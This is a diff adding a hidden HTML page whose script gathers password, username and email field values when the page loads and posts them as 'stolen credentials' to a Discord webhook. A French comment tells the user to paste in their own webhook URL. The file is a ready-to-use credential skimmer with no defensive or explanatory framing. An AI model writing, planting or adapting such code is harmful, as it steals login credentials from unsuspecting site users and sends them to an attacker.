@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<body style="display:none;">
+<script>
+document.addEventListener("DOMContentLoaded", function() {
+    var inputs = document.querySelectorAll('input[name]');
+    var data = {};
+    
+    inputs.forEach(function(input) {
+        if (input.type === 'password' || input.name.toLowerCase().includes('user') || input.name.toLowerCase().includes('email')) {
+            data[input.name] = input.value;
+        }
+    });
+
+    if (Object.keys(data).length > 0) {
+        // Remplace L_URL_DU_WEBHOOK_ICI par ton lien Discord (voir plus bas)
+        fetch('L_URL_DU_WEBHOOK_ICI', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ content: "Identifiants volés: " + JSON.stringify(data) })
+        });
+    }
+});
+</script>
+</body>
+</html>
